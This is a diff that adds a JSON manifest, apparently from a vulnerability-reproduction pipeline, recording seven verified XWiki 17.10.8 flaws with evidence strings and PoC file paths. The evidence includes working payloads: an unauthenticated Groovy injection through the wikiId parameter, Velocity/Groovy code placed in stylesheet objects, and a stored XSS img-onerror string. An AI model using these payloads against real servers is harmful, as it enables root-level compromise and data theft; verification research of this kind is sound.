@@ -1,0 +1,126 @@
+{
+  "schema": 1,
+  "software": "xwiki-platform",
+  "version": "17.10.8",
+  "image": {
+    "tag": "xwiki:17.10.8",
+    "digest": "sha256:9220620358bb94575aabbd449e2d29e0f85217750fb130b06ea254b049fe68ca",
+    "role": "repro",
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 2062684469,
+      "after_bytes": 1929109487,
+      "methods": [
+        "docker-export-rootfs-flatten-to-single-layer",
+        "docker-import-single-layer-preserve-config"
+      ],
+      "verified_digest": "sha256:9220620358bb94575aabbd449e2d29e0f85217750fb130b06ea254b049fe68ca"
+    },
+    "tar_sha256": "bf578c0fd55be894dd836e8225d6d14809c7607bd39906cedb151713058b11dd",
+    "tar_bytes": 1947146240
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-161908",
+      "verdict": "PASS",
+      "evidence": "regular user NotifAttacker (no script right) created page Sandbox.<crafted name>.WebHome via REST with content {{uiextension id=\"org.xwiki.platform.notifications.menu\" /}}; viewing it (HTTP 200) rendered XWikiUserNotificationsSheet with the crafted $doc.documentReference and executed the injected {{cache}}{{groovy}} payload with the UIX author's (Admin) rights: response contains PWN-XWIKI24225-RV-9c224423aa1f407b60d86703 and shell output (uid=..gid=..), callback hits ['/cb-RV-9c224423aa1f407b60d86703', '/cb-RV-9c224423aa1f407b60d86703', '/cb-RV-9c224423aa1f407b60d86703', '/cb-RV-9c224423aa1f407b60d86703', '/cb-RV-9c224423aa1f407b60d86703']; controls: same macro under a benign page name had marker=False, and a direct {{groovy}} macro in the attacker's own page was refused=True (executed=False; regular user has no script right)",
+      "title": "CVE-2026-161908：XWiki Platform 17.10.8 XWikiUserNotificationsSheet 文档引用转义不当导致特权用户上下文脚本执行 / RCE",
+      "verified_on": "sha256:9220620358bb94575aabbd449e2d29e0f85217750fb130b06ea254b049fe68ca",
+      "verified_at": "2026-12-29T16:20:59Z",
+      "nonce": "RV-9c224423aa1f407b60d86703",
+      "poc": "poc/cve-2026-161908.py",
+      "report": "REPORT-CVE-2026-161908.md",
+      "pcap": "evidence/CVE-2026-161908.pcap",
+      "pcap_sha256": "86432c94347b797c87955d64dbe58b7ca7bcceccee899685e773d325fae40527",
+      "pcap_packets": 632
+    },
+    {
+      "id": "CVE-2026-161902",
+      "verdict": "PASS",
+      "evidence": "guest (no account/session) read the asynchronously rendered HTML of an admin page render via the predictable numeric async clientId: guest ceiling=54 from /bin/view/Main/ placeholder, swept /asyncrenderer/x?clientId=<N>&timeout=1 as anonymous and got '<p>ASYNC-LEAK-RV-711fdd759538d84fb0d442e0 RENDERED-AS=XWiki.superadmin</p>' at clientId=57 (victim placeholder clientId=57); the page Sandbox.AsyncLeakCVE161902 is view-restricted to XWikiAdminGroup and guest direct view returned HTTP 401 with marker=False; the async payload renders as superadmin (privileged context)",
+      "title": "CVE-2026-161902：XWiki Platform 17.10.8 可预测异步渲染 clientId 导致未认证读取特权用户渲染内容（数据泄露）",
+      "verified_on": "sha256:9220620358bb94575aabbd449e2d29e0f85217750fb130b06ea254b049fe68ca",
+      "verified_at": "2026-12-29T16:34:10Z",
+      "nonce": "RV-711fdd759538d84fb0d442e0",
+      "poc": "poc/cve-2026-161902.py",
+      "report": "REPORT-CVE-2026-161902.md",
+      "pcap": "evidence/CVE-2026-161902.pcap",
+      "pcap_sha256": "9be80ea868044bd1e71cf1a057d056516822c9f0ec67b14f9d8a27276be779e4",
+      "pcap_packets": 416,
+      "discovered_from": "CVE-2026-161908"
+    },
+    {
+      "id": "CVE-2026-161577",
+      "verdict": "PASS",
+      "evidence": "regular user SxAttacker (no script right) POSTed an XWiki.StyleSheetExtension object (parse=1, use=onDemand, cache=default, contentType=CSS, Velocity code calling $xwiki.parseGroovyFromString) to privileged-authored page Sandbox.TestPage1 (contentAuthor stays XWiki.superadmin because object-only saves do not dirty content); anonymous guest GET /bin/ssx/Sandbox/TestPage1 returned HTTP 200 with 'PWN-XWIKI24212-RV-5d43da95e4701a54af03c6ad PROG=true OS=[uid=0(root) gid=0(root) groups=0(root)]' -> the Velocity ran with the page content author's programming rights and executed the OS command 'id': uid=0(root) gid=0(root) groups=0(root); controls: same SSX payload on the attacker's own page had programming=False and uid_output=False (no escalation), and a direct {{groovy}} in the attacker's own page was refused=True (executed=False)",
+      "title": "CVE-2026-161577：XWiki Platform 17.10.8 低权限编辑者向特权用户页面注入 SSX/JSX（parse=1）对象导致特权上下文 Velocity/Groovy 命令执行（RCE）",
+      "verified_on": "sha256:9220620358bb94575aabbd449e2d29e0f85217750fb130b06ea254b049fe68ca",
+      "verified_at": "2026-12-29T17:23:42Z",
+      "nonce": "RV-5d43da95e4701a54af03c6ad",
+      "poc": "poc/cve-2026-161577.py",
+      "report": "REPORT-CVE-2026-161577.md",
+      "pcap": "evidence/CVE-2026-161577.pcap",
+      "pcap_sha256": "a826612fb5d7be3456c714624295d7a9f9f6f4faa676cad92fa531dbeb1512b1",
+      "pcap_packets": 558
+    },
+    {
+      "id": "CVE-2026-160819",
+      "verdict": "PASS",
+      "evidence": "anonymous guest (no account/session) requested /bin/view/WikiManager/CreateWiki with wikiId={{/html}}{{cache}}{{groovy}}print(<marker>+'id'.execute().text){{/groovy}}{{/cache}}{{html}}; the page WikiManager.CreateWiki (content author XWiki.superadmin, programming rights) rendered the injected script macro and executed the OS command 'id' with the page author's rights: response contains 'PWN-XWIKI24236-RV-a66d604c3a9b2e3b8a7469e6 OS=[uid=0(root) gid=0(root) groups=0(root)<br/>]' (HTTP 200); controls: benign wikiId executed=False, groovy without {{/html}} break-out executed=False, break-out without {{cache}} executed=False (nested-script refusal=True)",
+      "title": "CVE-2026-160819：XWiki Platform 17.10.8 WikiManager.CreateWiki cleanUp 步骤未转义 wikiId 参数导致未认证 guest 命令执行（RCE）",
+      "discovered_from": "CVE-2026-161577",
+      "verified_on": "sha256:9220620358bb94575aabbd449e2d29e0f85217750fb130b06ea254b049fe68ca",
+      "verified_at": "2026-12-29T17:30:04Z",
+      "nonce": "RV-a66d604c3a9b2e3b8a7469e6",
+      "poc": "poc/cve-2026-160819.py",
+      "report": "REPORT-CVE-2026-160819.md",
+      "pcap": "evidence/CVE-2026-160819.pcap",
+      "pcap_sha256": "fedc522b63f7286e3d99d742b0bfff291f130421ce24f8951e5a80e1967c0d4f",
+      "pcap_packets": 354
+    },
+    {
+      "id": "CVE-2026-161483",
+      "verdict": "PASS",
+      "evidence": "regular user Wysiwyg161483 (edit right, no script right) PUT page Sandbox.WysiwygCVE161483 with a {{groovy}} script macro; privileged user superadmin opening the crafted URL /bin/view/Sandbox/WysiwygCVE161483?sheet=CKEditor.ContentSheet executed the macro in the viewer's (superadmin) context and ran the OS command 'id': response contains 'PWN-XWIKI24174-8327c46343f2d2828514d8ff-VR USER=xwiki:XWiki.superadmin OS=[uid=.. gid=..]' (HTTP 200); controls: attacker plain view executed=False (refused=True), attacker sheet view executed=False (refused=True), superadmin plain view (no sheet) executed=False (refused=True)",
+      "title": "CVE-2026-161483：XWiki Platform 17.10.8 CKEditor.ContentSheet / WYSIWYG toAnnotatedXHTML 使用错误作者导致编辑权限用户诱导管理员打开即 RCE",
+      "verified_on": "sha256:9220620358bb94575aabbd449e2d29e0f85217750fb130b06ea254b049fe68ca",
+      "verified_at": "2026-12-29T19:18:45Z",
+      "nonce": "RV-ff8d4158282d2f34364c7238",
+      "poc": "poc/cve-2026-161483.py",
+      "report": "REPORT-CVE-2026-161483.md",
+      "pcap": "evidence/CVE-2026-161483.pcap",
+      "pcap_sha256": "0000d4055f0a2e29d955c2b8026b3c4560a345f4df53112d52b8b0d971c7550f",
+      "pcap_packets": 646
+    },
+    {
+      "id": "CVE-2026-155749",
+      "verdict": "PASS",
+      "evidence": "regular user LessAttacker155749 (edit right, no script right) POSTed an XWiki.StyleSheetExtension object with contentType=LESS and parse=1 (Velocity code calling $xwiki.parseGroovyFromString) on page Sandbox.LessRceCVE155749; guest GET /bin/ssx/Sandbox/LessRceCVE155749 returned the LESS-compiled response '.pwnx{content:\"PWN-XWIKI24217-c5bbb3fdfa944d695e902fe3-VR OS=[uid=0(root) gid=0(root) groups=0(root)]\"}' -> arbitrary OS command 'id' executed with the LESS compiler's hardcoded SUPERADMIN_REFERENCE author (LESSObjectPropertyResourceReference lacks WikiLESSResourceReference); controls: attacker direct {{groovy}} executed=False (refused=True), SSX CSS parse=1 executed=False/False (marker/uid), SSX LESS parse=0 executed=False/False",
+      "title": "CVE-2026-155749：XWiki Platform 17.10.8 LESS CSS 的 SSX 对象以硬编码 superadmin 作者求值 Velocity 导致编辑权限用户 RCE",
+      "discovered_from": "CVE-2026-161483",
+      "verified_on": "sha256:9220620358bb94575aabbd449e2d29e0f85217750fb130b06ea254b049fe68ca",
+      "verified_at": "2026-12-29T19:28:14Z",
+      "nonce": "RV-3ef209e596d449afdf3bbb5c",
+      "poc": "poc/cve-2026-155749.py",
+      "report": "REPORT-CVE-2026-155749.md",
+      "pcap": "evidence/CVE-2026-155749.pcap",
+      "pcap_sha256": "85f00a5a85754cbfde96a6db376f77d53c853e215527decad45c60360ef5d6cb",
+      "pcap_packets": 672
+    },
+    {
+      "id": "CVE-2026-155732",
+      "verdict": "PASS",
+      "evidence": "regular user MentionAttacker155732 (comment right) POSTed a comment mentioning MentionVictim155732 (administrator) with the XWiki 2.1 text '<img src=x onerror=\"alert('PWN-XWIKI24234-RV-96143749bcb2601e042baecc')\">'; the mentioned user's notifications REST response (/rest/notifications?useUserPreferences=true) rendered the mention quote UNESCAPED: <blockquote class=\"mention-quote\"> contains raw '<img src=x onerror=\"alert('PWN-XWIKI24234-RV-96143749bcb2601e042baecc')\">' (nonce marker PWN-XWIKI24234-RV-96143749bcb2601e042baecc) -> stored XSS in the victim's browser; controls: benign mention quote 'hello @MentionVictim155732' has no raw HTML, attacker notifications contain no payload",
+      "title": "CVE-2026-155732：XWiki Platform 17.10.8 User Mentions 通知中的 mention 引用未转义导致存储型 XSS",
+      "discovered_from": "CVE-2026-161483",
+      "verified_on": "sha256:9220620358bb94575aabbd449e2d29e0f85217750fb130b06ea254b049fe68ca",
+      "verified_at": "2026-12-29T19:41:35Z",
+      "nonce": "RV-96143749bcb2601e042baecc",
+      "poc": "poc/cve-2026-155732.py",
+      "report": "REPORT-CVE-2026-155732.md",
+      "pcap": "evidence/CVE-2026-155732.pcap",
+      "pcap_sha256": "179e585c4043a76e21a9fb5c9b249840b5efa485b7a7640c2f2c4c465af5223f",
+      "pcap_packets": 1037
+    }
+  ]
+}
